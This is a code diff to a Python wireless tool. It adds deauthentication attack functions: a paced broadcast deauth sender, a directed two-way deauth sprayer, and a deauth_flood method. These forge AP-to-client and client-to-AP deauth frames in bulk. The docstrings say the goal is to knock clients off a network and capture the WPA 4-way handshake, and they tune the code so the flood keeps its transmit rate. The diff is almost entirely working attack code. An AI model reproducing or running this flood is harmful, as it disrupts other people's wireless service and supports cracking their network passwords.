@@ -245,8 +245,9 @@ class WlanInterface:
         """One 802.11 deauth MPDU addressed dest←src, reason 7, destination-keyed ACK NAV."""
         return build_deauth(dest, src, ap_mac, 7, duration=deauth_nav_bytes(dest_str))
 
-    async def deauth_broadcast(self, ap_bssid: str, count: int = 20) -> int:
-        """Spray AP→broadcast de-auth frames. The caller has this card tuned to the AP's channel."""
+    async def deauth_broadcast(self, ap_bssid: str, count: int = 20, pace: float = 0.01) -> int:
+        """Spray AP→broadcast de-auth frames. The caller has this card tuned to the AP's channel.
+        ``pace`` is the inter-frame delay; drop it for an aggressive flood."""
         ap_bssid = ap_bssid.lower()
         ap_mac = str_to_mac(ap_bssid)
         bcast = b"\xff\xff\xff\xff\xff\xff"
@@ -255,8 +256,48 @@ class WlanInterface:
                     count, self.current_channel, ap_bssid)
         for _ in range(count):
             await self.send_no_wait(frame)
-            await asyncio.sleep(0.01)
+            if pace:
+                await asyncio.sleep(pace)
         return count
+
+    async def deauth_client_fast(self, ap_bssid: str, client_bssid: str, count: int = 8) -> int:
+        """Fire-and-forget directed de-auth both ways, NO ACK-watching. send_until_ack (the slow
+        path) toggles rx-ack mode and polls for a link-ACK per frame, which the TUI event loop
+        starves into a dribble; this just sprays, so a handshake-capture flood keeps up."""
+        ap_bssid = ap_bssid.lower(); client_bssid = client_bssid.lower()
+        ap_mac = str_to_mac(ap_bssid); cl_mac = str_to_mac(client_bssid)
+        to_client = self._deauth_frame(cl_mac, ap_mac, ap_mac, client_bssid)   # AP→Client
+        to_ap = self._deauth_frame(ap_mac, cl_mac, ap_mac, ap_bssid)           # Client→AP
+        for _ in range(count):
+            await self.send_no_wait(to_client)
+            await self.send_no_wait(to_ap)
+        return count * 2
+
+    async def deauth_flood(self, ap_bssid: str, client_macs: List[str],
+                           duration_s: float = 0.25, pace: float = 0.003) -> int:
+        """Loop-starvation-proof de-auth flood for handshake capture. Build the directed (both
+        directions, per client) + broadcast de-auth MPDUs once, then hand the whole burst to the
+        driver's ``inject_flood`` (ONE executor hop) so the Textual render loop cannot throttle the
+        TX cadence the way a per-frame ``send_no_wait`` loop is (observed: 2 bursts/120 s, 0 EAPOL).
+        The caller keeps this card parked on the AP channel and leaves a reconnect gap between
+        bursts so the client can complete the 4-way we are trying to catch. Reflects what actually
+        went out on the de-auth meter."""
+        ap_bssid = ap_bssid.lower()
+        ap_mac = str_to_mac(ap_bssid)
+        bcast = self._deauth_frame(b"\xff\xff\xff\xff\xff\xff", ap_mac, ap_mac,
+                                   "ff:ff:ff:ff:ff:ff")
+        mpdus: List[bytes] = [bcast, bcast]
+        for c in client_macs:
+            c = c.lower()
+            cl = str_to_mac(c)
+            mpdus.append(self._deauth_frame(cl, ap_mac, ap_mac, c))         # AP -> client
+            mpdus.append(self._deauth_frame(ap_mac, cl, ap_mac, ap_bssid))  # client -> AP
+        sent = await self.driver.inject_flood(mpdus, duration_s=duration_s, pace_s=pace)
+        if self.on_tx and sent:
+            rep = mpdus[0]
+            for _ in range(sent):
+                self.on_tx(rep)                  # move the DEAUTH meter by what truly went out
+        return sent
 
     async def deauth_client(self, ap_bssid: str, client_bssid: str,
                             rounds: int = 10) -> DeauthResult:
